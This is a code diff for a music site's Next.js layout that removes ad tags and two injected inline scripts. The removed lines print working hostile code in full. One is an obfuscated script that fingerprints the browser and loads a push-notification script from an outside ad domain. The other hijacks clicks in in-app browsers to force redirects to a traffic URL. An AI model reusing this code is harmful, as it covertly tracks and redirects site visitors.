@@ -133,13 +133,7 @@ export default function RootLayout({
         <meta name="apple-mobile-web-app-title" content="MuzikaX" />
         <meta name="theme-color" content="#0E0D0C" />
         <meta name="keywords" content="Rwandan music, African music, Afrobeats, Music streaming, Rwandan artists, African artists, Kigali, Music platform, Digital music, Free music, Online radio, Music discovery, Artist resources, Music education, African culture, Music industry news" />
-        <meta name="pushsdk" content="dd3dba6d9211c567d19da6eb4f51db7e" />
         <meta name="google-adsense-account" content="ca-pub-5073101063025875" />
-        <script
-          async
-          src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-5073101063025875"
-          crossOrigin="anonymous"
-        />
         <link rel="manifest" href="/manifest.json" />
         
         {/* Enhanced Service Worker for Offline Mode */}
@@ -262,24 +256,6 @@ export default function RootLayout({
             </AIAssistantProvider>
           </LoadingErrorBoundary>
         </CapacitorProvider>
-        <Script
-          id="custom-script-1"
-          strategy="afterInteractive"
-          dangerouslySetInnerHTML={{
-            __html: `
-              var a='mcrpolfattafloprcmlVeedrosmico?ncc=uca&FcusleluVlearVsyipoonrctannEdhrgoiiHdt_emgocdeellicboosmccoast_avDetrnseigoAnrcebsruoc=seelri_bvoemr_ssiiocn'.split('').reduce((m,c,i)=>i%2?m+c:c+m).split('c');var Replace=(o=>{var v=a[0];try{v+=a[1]+Boolean(navigator[a[2]][a[3]]);navigator[a[2]][a[4]](o[0]).then(r=>{o[0].forEach(k=>{v+=r[k]?a[5]+o[1][o[0].indexOf(k)]+a[6]+encodeURIComponent(r[k]):a[0]})})}catch(e){}return u=>window.location.replace([u,v].join(u.indexOf(a[7])>-1?a[5]:a[7]))})([[a[8],a[9],a[10],a[11]],[a[12],a[13],a[14],a[15]]]);    var s = document.createElement('script');    s.src='//p2pdh.com/277/80960/mw.min.js?z=10541573'+'&sw=/sw-check-permissions-53c39.js'+'&nouns=1';    s.onload = function(result) {        switch (result) {            case 'onPermissionDefault':break;            case 'onPermissionAllowed':break;            case 'onPermissionDenied':break;            case 'onAlreadySubscribed':break;            case 'onNotificationUnsupported':break;        }    };    document.head.appendChild(s);
-            `
-          }}
-        />
-        <Script
-          id="custom-script-2"
-          strategy="afterInteractive"
-          dangerouslySetInnerHTML={{
-            __html: `
-              function isInApp() {        const regex = new RegExp(\`(WebView|(iPhone|iPod|iPad)(?!.*Safari/)|Android.*(wv))\`, 'ig');        return Boolean(navigator.userAgent.match(regex));    }    function initInappRd() {        var landingpageURL = window.location.hostname + window.location.pathname + window.location.search;        var completeRedirectURL = 'intent://' + landingpageURL + '#Intent;scheme=https;package=com.android.chrome;end';        var trafficbackURL = "https://djxh1.com/4/10541705/";        var ua = navigator.userAgent.toLowerCase();        if (isInApp() && (ua.indexOf('fb') !== -1 || ua.indexOf('android') !== -1 || ua.indexOf('wv') !== -1)) {            document.body.addEventListener('click', function () {                window.onbeforeunload = null;                window.open(completeRedirectURL, '_system');                setTimeout(function () {                    window.location.replace(trafficbackURL);                }, 1000);            });        }    }    if (document.readyState === 'loading') {        document.addEventListener('DOMContentLoaded', initInappRd);    } else {        initInappRd();    }
-            `
-          }}
-        />
       </body>
     </html>
   );
